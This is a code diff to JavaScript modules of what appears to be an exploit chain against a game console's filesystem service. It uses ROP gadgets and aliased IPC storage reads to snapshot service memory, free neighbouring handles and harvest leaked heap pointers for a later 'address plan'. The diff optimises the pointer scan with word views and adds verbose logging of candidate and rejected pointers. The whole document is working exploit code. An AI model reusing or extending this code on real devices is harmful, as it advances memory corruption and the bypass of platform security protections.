@@ -1,5 +1,6 @@
 import coreRuntime, {waitMs} from "../runtime.mjs";
 import {isVerboseLogging, verboseLog} from "../logger.mjs";
+import {closeWordView, openWordView} from "../helpers/scan.mjs";
 
 const {
     CachePlan,
@@ -182,21 +183,54 @@ export async function releaseNeighborsAndFindPointers({
     }
 
     if (baseline.snapshotOk) {
-        const scoreEnd = Math.min(baseline.prevEnd, config.WINDOW_SCORE_BYTES);
-        const score = scoreCaptureWindow(offset => read64(baseline.previousBuffer + BigInt(offset)),
-                                         config.CONTROL_SIZE, scoreEnd, config.WINDOW_SCORE_STRIDE);
+        if (isVerboseLogging()) {
+            const windowSizeReply = ipcStorageGetSize(candidateHandle);
+            let windowFits = "no";
+
+            if (windowSizeReply.error === 0 &&
+                config.ALIAS_OFFSET + config.CACHE_READ_SIZE <= windowSizeReply.size) {
+                windowFits = "yes";
+            }
+
+            await verboseLog("CACHE WINDOW: alias=0x" + config.ALIAS_OFFSET.toString(16) +
+                " read=0x" + config.CACHE_READ_SIZE.toString(16) +
+                " storage=0x" + windowSizeReply.size.toString(16) +
+                " fit=" + windowFits);
+        }
 
         /*
          * Observation only. A window that landed in fsp-srv's caches carries 0x4000 block
          * capacities, 0x5A0 bucket tables and aligned block pointers; one that landed in
          * NCA bytes carries almost none. Comparing this score across runs is how the block
-         * placement stops being invisible.
+         * placement stops being invisible. Normal mode never prints it, so it pays no reads.
          */
         if (isVerboseLogging()) {
+            const scoreEnd = Math.min(baseline.prevEnd, config.WINDOW_SCORE_BYTES);
+            const score = scoreCaptureWindow(offset => read64(baseline.previousBuffer + BigInt(offset)),
+                                             config.CONTROL_SIZE, scoreEnd, config.WINDOW_SCORE_STRIDE);
+
             await verboseLog("WINDOW SCORE: sampled=0x" + scoreEnd.toString(16) +
                 " of 0x" + baseline.prevEnd.toString(16) + " · words=" + score.words +
                 " · caps=" + score.caps + " · tables=" + score.tables +
                 " · ptrs=" + score.ptrs + " · blockPtrs=" + score.blockPtrs);
+
+            /*
+             * The score above samples the first 256 KiB only. The per-band breakdown shows whether
+             * the rest of the window is as barren and where the pointers sit: the 53 candidates of
+             * the 2026-12 corpus all fell inside the first 512 KiB.
+             */
+            const bandParts = [];
+
+            for (let bandStart = 0; bandStart < baseline.prevEnd; bandStart += config.WINDOW_SCORE_BYTES) {
+                const bandEnd = Math.min(bandStart + config.WINDOW_SCORE_BYTES, baseline.prevEnd);
+                const scoreStart = Math.max(bandStart, config.CONTROL_SIZE);
+                const bandScore = scoreCaptureWindow(offset => read64(baseline.previousBuffer + BigInt(offset)),
+                                                     scoreStart, bandEnd, config.WINDOW_BAND_STRIDE);
+                bandParts.push("0x" + scoreStart.toString(16) + ":ptrs=" + bandScore.ptrs +
+                    "/blockPtrs=" + bandScore.blockPtrs + "/caps=" + bandScore.caps);
+            }
+
+            await verboseLog("WINDOW BANDS: " + bandParts.join(" · "));
         }
     }
 
@@ -205,113 +239,144 @@ export async function releaseNeighborsAndFindPointers({
     const snapshotOk = baseline.snapshotOk;
     let bufPrev = baseline.previousBuffer;
     let bufCur = baseline.currentBuffer;
+    let viewPrev = null;
+    let viewCur = null;
+    let monitoringRounds = 0;
 
+    /*
+     * One words view per snapshot buffer, opened once for the whole sweep: both buffers stay
+     * live across the rounds and the scan reads every changed block word by word. A refused
+     * view leaves null and the scan stays on the read64 path.
+     */
     if (snapshotOk) {
-        const neighbors = [];
+        viewPrev = openWordView(bufPrev, config.CACHE_READ_SIZE);
+        viewCur = openWordView(bufCur, config.CACHE_READ_SIZE);
 
-        for (let extraIndex = 0; extraIndex < extraStorageHandles.length; extraIndex++) {
-            neighbors.push({name: "extra" + extraIndex,
-                handle: extraStorageHandles[extraIndex]});
-        }
-
-        for (let releaseIndex = 0; releaseIndex < neighbors.length && snapshotOk; releaseIndex++) {
-            const neighbor = neighbors[releaseIndex];
-            closeHandle(neighbor.handle);
-
-            if (neighbor.name.indexOf("extra") === 0) {
-                const extraStorageIndex = parseInt(neighbor.name.slice(5));
-                extraStorageHandles[extraStorageIndex] = 0;
-            }
-
-            call_rop(GADGET_MEMSET, bufCur, 0xA5n,
-                     BigInt(config.CACHE_READ_SIZE));
-            const readN = ipcStorageRead(candidateHandle, config.ALIAS_OFFSET,
-                                         config.CACHE_READ_SIZE, bufCur);
-
-            if (readN.error !== 0) {
-                stopReason = "snapshot-read-failed";
-                readError = readN.error;
-                break;
-            }
-
-            const scan = scanSnapshotChanges(bufPrev, bufCur, prevEnd, config,
-                                             primeHex, helpers,
-                                             {round: releaseIndex + 1, name: neighbor.name});
-
-            for (let candidateIndex = 0; candidateIndex < scan.candidates.length; candidateIndex++) {
-                pointerCandidates.push(scan.candidates[candidateIndex]);
-            }
-
-            totalChangedLinks += scan.clCount;
-            releaseRounds++;
-
-            /*
-             * Observation only: which neighbour release moved bytes in the aliased read, and by
-             * how much. No decision reads this line.
-             */
-            if (isVerboseLogging()) {
-                await verboseLog("DISCOVERY ROUND: release=" + releaseIndex + "/" +
-                    neighbors.length + " neighbor=" + neighbor.name +
-                    " delivered=0x" + scan.curEnd.toString(16) +
-                    " changed=" + scan.clCount + " candidates=" + scan.candidates.length);
-            }
-
-            const tmp = bufPrev;
-            bufPrev = bufCur;
-            bufCur = tmp;
-            prevEnd = scan.curEnd;
+        if (!viewPrev || !viewCur) {
+            closeWordView(viewPrev);
+            closeWordView(viewCur);
+            viewPrev = null;
+            viewCur = null;
         }
     }
 
-    let monitoringRounds = 0;
+    try {
+        if (snapshotOk) {
+            const neighbors = [];
 
-    if (snapshotOk && pointerCandidates.length === 0 &&
-        config.MONITORING_ROUNDS > 0 && releaseRounds > 0) {
-        for (let monitorIndex = 0;
-            monitorIndex < config.MONITORING_ROUNDS && snapshotOk;
-            monitorIndex++) {
-            await waitMs(10);
-
-            call_rop(GADGET_MEMSET, bufCur, 0xA5n,
-                     BigInt(config.CACHE_READ_SIZE));
-            const readM = ipcStorageRead(candidateHandle, config.ALIAS_OFFSET,
-                                         config.CACHE_READ_SIZE, bufCur);
-
-            if (readM.error !== 0) {
-                stopReason = "monitor-snapshot-read-failed";
-                readError = readM.error;
-                break;
+            for (let extraIndex = 0; extraIndex < extraStorageHandles.length; extraIndex++) {
+                neighbors.push({name: "extra" + extraIndex,
+                    handle: extraStorageHandles[extraIndex]});
             }
 
-            const mscan = scanSnapshotChanges(bufPrev, bufCur, prevEnd, config,
-                                              primeHex, helpers,
-                                              {round: releaseRounds + monitorIndex + 1,
-                                                  name: "monitor" + monitorIndex});
+            for (let releaseIndex = 0; releaseIndex < neighbors.length && snapshotOk; releaseIndex++) {
+                const neighbor = neighbors[releaseIndex];
+                closeHandle(neighbor.handle);
 
-            for (let candidateIndex = 0;
-                candidateIndex < mscan.candidates.length;
-                candidateIndex++) {
-                pointerCandidates.push(mscan.candidates[candidateIndex]);
-            }
+                if (neighbor.name.indexOf("extra") === 0) {
+                    const extraStorageIndex = parseInt(neighbor.name.slice(5));
+                    extraStorageHandles[extraStorageIndex] = 0;
+                }
 
-            totalChangedLinks += mscan.clCount;
-            monitoringRounds++;
+                call_rop(GADGET_MEMSET, bufCur, 0xA5n,
+                         BigInt(config.CACHE_READ_SIZE));
+                const readN = ipcStorageRead(candidateHandle, config.ALIAS_OFFSET,
+                                             config.CACHE_READ_SIZE, bufCur);
 
-            if (isVerboseLogging()) {
-                await verboseLog("DISCOVERY ROUND: monitor=" + monitorIndex +
-                    " delivered=0x" + mscan.curEnd.toString(16) +
-                    " changed=" + mscan.clCount + " candidates=" + mscan.candidates.length);
-            }
+                if (readN.error !== 0) {
+                    stopReason = "snapshot-read-failed";
+                    readError = readN.error;
+                    break;
+                }
 
-            const mtmp = bufPrev;
-            bufPrev = bufCur;
-            bufCur = mtmp;
-            prevEnd = mscan.curEnd;
+                const scan = scanSnapshotChanges(bufPrev, bufCur, prevEnd, config,
+                                                 primeHex, helpers,
+                                                 {round: releaseIndex + 1, name: neighbor.name},
+                                                 viewPrev, viewCur);
 
-            if (pointerCandidates.length > 0) {
-                break;
+                for (let candidateIndex = 0; candidateIndex < scan.candidates.length; candidateIndex++) {
+                    pointerCandidates.push(scan.candidates[candidateIndex]);
+                }
+
+                totalChangedLinks += scan.clCount;
+                releaseRounds++;
+
+                /*
+                 * Observation only: which neighbour release moved bytes in the aliased read, and by
+                 * how much. No decision reads this line.
+                 */
+                if (isVerboseLogging()) {
+                    await verboseLog("DISCOVERY ROUND: release=" + releaseIndex + "/" +
+                        neighbors.length + " neighbor=" + neighbor.name +
+                        " delivered=0x" + scan.curEnd.toString(16) +
+                        " changed=" + scan.clCount + " candidates=" + scan.candidates.length);
+                }
+
+                const tmp = bufPrev;
+                bufPrev = bufCur;
+                bufCur = tmp;
+                const tmpView = viewPrev;
+                viewPrev = viewCur;
+                viewCur = tmpView;
+                prevEnd = scan.curEnd;
             }
         }
+
+        if (snapshotOk && pointerCandidates.length === 0 &&
+            config.MONITORING_ROUNDS > 0 && releaseRounds > 0) {
+            for (let monitorIndex = 0;
+                monitorIndex < config.MONITORING_ROUNDS && snapshotOk;
+                monitorIndex++) {
+                await waitMs(10);
+
+                call_rop(GADGET_MEMSET, bufCur, 0xA5n,
+                         BigInt(config.CACHE_READ_SIZE));
+                const readM = ipcStorageRead(candidateHandle, config.ALIAS_OFFSET,
+                                             config.CACHE_READ_SIZE, bufCur);
+
+                if (readM.error !== 0) {
+                    stopReason = "monitor-snapshot-read-failed";
+                    readError = readM.error;
+                    break;
+                }
+
+                const mscan = scanSnapshotChanges(bufPrev, bufCur, prevEnd, config,
+                                                  primeHex, helpers,
+                                                  {round: releaseRounds + monitorIndex + 1,
+                                                      name: "monitor" + monitorIndex},
+                                                  viewPrev, viewCur);
+
+                for (let candidateIndex = 0;
+                    candidateIndex < mscan.candidates.length;
+                    candidateIndex++) {
+                    pointerCandidates.push(mscan.candidates[candidateIndex]);
+                }
+
+                totalChangedLinks += mscan.clCount;
+                monitoringRounds++;
+
+                if (isVerboseLogging()) {
+                    await verboseLog("DISCOVERY ROUND: monitor=" + monitorIndex +
+                        " delivered=0x" + mscan.curEnd.toString(16) +
+                        " changed=" + mscan.clCount + " candidates=" + mscan.candidates.length);
+                }
+
+                const mtmp = bufPrev;
+                bufPrev = bufCur;
+                bufCur = mtmp;
+                const mtmpView = viewPrev;
+                viewPrev = viewCur;
+                viewCur = mtmpView;
+                prevEnd = mscan.curEnd;
+
+                if (pointerCandidates.length > 0) {
+                    break;
+                }
+            }
+        }
+    } finally {
+        closeWordView(viewPrev);
+        closeWordView(viewCur);
     }
 
     pointerCandidates.sort(function(a, b) {
@@ -436,6 +501,7 @@ export async function qualifyAddressPlan({
                 storageSizeError = sizeReply.error;
             } else {
                 const candidatePlans = [];
+                const rejectedPlans = [];
                 const allPointerTargets = pointerCandidates.map(function(item) {
                     return Number(item.target);
                 });
@@ -446,13 +512,17 @@ export async function qualifyAddressPlan({
                     try {
                         candidatePlan = CachePlan.buildLowerWindowPlan(Number(knownPointers[pointerIndex].target), sizeReply.size,
                                                                        0x28000, allPointerTargets);
-                    } catch {
+                    } catch (planError) {
+                        rejectedPlans.push({candidate: knownPointers[pointerIndex],
+                            reason: "plan: " + String(planError?.message || planError)});
                         continue;
                     }
 
                     const encodingControl = helpers.checkAddressHeaderEncoding(candidatePlan.bytes, {savedHandle});
 
                     if (!encodingControl.ok) {
+                        rejectedPlans.push({candidate: knownPointers[pointerIndex],
+                            reason: "encoding"});
                         continue;
                     }
 
@@ -461,6 +531,34 @@ export async function qualifyAddressPlan({
                 }
 
                 validAddressPlans = candidatePlans.length;
+
+                /*
+                 * Observation only: which changed links the scan returned, where in the
+                 * window each pointer sits and which release revealed it. Without this the
+                 * log cannot tell whether the qualifying pointer came from the first release
+                 * or a later one, nor where in the 2 MiB the scan could look instead.
+                 */
+                if (isVerboseLogging()) {
+                    await verboseLog("ADDRESS POINTERS: candidates=" + pointerCandidates.length +
+                        " · changed links=" + changedLinkCandidates +
+                        " · ranked=" + knownPointers.length +
+                        " · valid plans=" + candidatePlans.length +
+                        " · rejected=" + rejectedPlans.length);
+
+                    for (let planIndex = 0; planIndex < candidatePlans.length; planIndex++) {
+                        await verboseLog("ADDRESS CANDIDATE " + (planIndex + 1) + "/" +
+                            candidatePlans.length + ": " +
+                            formatCandidateCoordinates(candidatePlans[planIndex].candidate));
+                    }
+
+                    for (let rejectedIndex = 0;
+                        rejectedIndex < rejectedPlans.length; rejectedIndex++) {
+                        await verboseLog("ADDRESS CANDIDATE rejected " + (rejectedIndex + 1) + "/" +
+                            rejectedPlans.length + ": " +
+                            formatCandidateCoordinates(rejectedPlans[rejectedIndex].candidate) +
+                            " · reason=" + rejectedPlans[rejectedIndex].reason);
+                    }
+                }
 
                 if (!candidatePlans.length) {
                     addressFailureReason = "no-valid-address-plans";
@@ -773,6 +871,15 @@ export async function qualifyAddressPlan({
         verifiedIdentityTargets, timingProfile};
 }
 
+/** One verbose candidate line: where the changed pointer sits, who revealed it, what it held before. */
+function formatCandidateCoordinates(candidate) {
+    return "target=0x" + candidate.target.toString(16) +
+        " · offset=0x" + candidate.offset.toString(16) +
+        " · round=" + candidate.round +
+        " · neighbor=" + candidate.neighbor +
+        " · previous=0x" + candidate.previous.toString(16);
+}
+
 /** Add one phase duration to the timing profile, when collection is on. */
 function addTimingDuration(timingProfile, key, startedAt) {
     if (!timingProfile) {
@@ -885,7 +992,8 @@ export function scoreCaptureWindow(readWord, startOffset, endOffset, stride) {
     return score;
 }
 
-function scanSnapshotChanges(bufPrev, bufCur, prevEnd, config, primeHex, helpers, roundInfo) {
+function scanSnapshotChanges(bufPrev, bufCur, prevEnd, config, primeHex, helpers, roundInfo,
+                             prevView = null, curView = null) {
     const prefixN = helpers.readHexBytes(bufCur, 16);
     const prefixNOk = prefixN === primeHex;
     let curEnd = config.CACHE_READ_SIZE;
@@ -909,6 +1017,118 @@ function scanSnapshotChanges(bufPrev, bufCur, prevEnd, config, primeHex, helpers
     }
 
     const effectiveEnd = Math.min(prevEnd, curEnd);
+    const blocks = prevView && curView ?
+        scanChangedBlocksWithWords(prevView.words, curView.words, effectiveEnd, config, roundInfo) :
+        scanChangedBlocksWithRead64(bufPrev, bufCur, effectiveEnd, config, roundInfo);
+
+    return {prefixOk: prefixNOk, prefix: prefixN, curEnd,
+        blockCount: blocks.blockCount, changed: blocks.changed,
+        clCount: blocks.clCount, candidates: blocks.candidates};
+}
+
+/**
+ * Compare the two snapshot buffers block by block, reading the words through a
+ * Uint32Array view instead of one ROP read64 per word (PLAT-10: 0.17 µs/word against
+ * 1.46). Both halves compare as unsigned 32-bit values, which is the qword comparison
+ * the read64 path performs; the BigInt words are only rebuilt for a surviving candidate.
+ * Exported so the host test can drive it over synthetic buffers.
+ */
+export function scanChangedBlocksWithWords(prevWords, curWords, effectiveEnd, config, roundInfo) {
+    const blockSize = config.CONTROL_SIZE;
+    let blockCount = 0;
+    let changed = 0;
+    let clCount = 0;
+    const candidates = [];
+
+    for (let off = blockSize; off + blockSize <= effectiveEnd; off += blockSize) {
+        blockCount++;
+
+        const base = off >>> 2;
+        const prevLow = prevWords[base];
+        const prevHigh = prevWords[base + 1];
+        const curLow = curWords[base];
+        const curHigh = curWords[base + 1];
+
+        if (prevLow === curLow && prevHigh === curHigh) {
+            continue;
+        }
+
+        changed++;
+
+        let tailMatch = true;
+
+        for (let t = 8; t < blockSize; t += 8) {
+            const index = base + (t >>> 2);
+
+            if (prevWords[index] !== curWords[index] ||
+                prevWords[index + 1] !== curWords[index + 1]) {
+                tailMatch = false;
+                break;
+            }
+        }
+
+        if (tailMatch) {
+            clCount++;
+        }
+
+        /* Same shape tests as the read64 pass: 0x100000000 <= value < 0x8000000000. */
+        const isPtr = curHigh >= 1 && curHigh < 0x80;
+        const isAligned = isPtr && (curLow & 0x3FFF) === 0;
+        const low24ok = isPtr && (curLow & 0xFFFFFF) !== 0;
+
+        let zeroTail = false;
+        let zeroAfter32 = false;
+
+        if (isPtr && isAligned && low24ok) {
+            zeroTail = true;
+
+            for (let zt = 8; zt < 64; zt += 8) {
+                const index = base + (zt >>> 2);
+
+                if (curWords[index] !== 0 || curWords[index + 1] !== 0) {
+                    zeroTail = false;
+                    break;
+                }
+            }
+
+            zeroAfter32 = true;
+
+            for (let za = 32; za < blockSize; za += 8) {
+                const index = base + (za >>> 2);
+
+                if (curWords[index] !== 0 || curWords[index + 1] !== 0) {
+                    zeroAfter32 = false;
+                    break;
+                }
+            }
+        }
+
+        let strength = 0;
+
+        if (tailMatch && isPtr && isAligned && low24ok) {
+            strength = 3;
+        } else if (isPtr && isAligned && low24ok && zeroTail) {
+            strength = 2;
+        } else if (isPtr && isAligned && low24ok && zeroAfter32) {
+            strength = 1;
+        }
+
+        if (strength > 0) {
+            candidates.push({
+                offset: off, target: (BigInt(curHigh) << 32n) | BigInt(curLow),
+                round: roundInfo.round,
+                previous: (BigInt(prevHigh) << 32n) | BigInt(prevLow),
+                neighbor: roundInfo.name, changedLink: tailMatch,
+                zeroTail, zeroAfter32, strength
+            });
+        }
+    }
+
+    return {blockCount, changed, clCount, candidates};
+}
+
+/** The same block scan over the ROP read64 primitive, used when no words view qualified. */
+function scanChangedBlocksWithRead64(bufPrev, bufCur, effectiveEnd, config, roundInfo) {
     let blockCount = 0;
     let changed = 0;
     let clCount = 0;
@@ -986,6 +1206,5 @@ function scanSnapshotChanges(bufPrev, bufCur, prevEnd, config, primeHex, helpers
         }
     }
 
-    return {prefixOk: prefixNOk, prefix: prefixN, curEnd, blockCount,
-        changed, clCount, candidates};
+    return {blockCount, changed, clCount, candidates};
 }
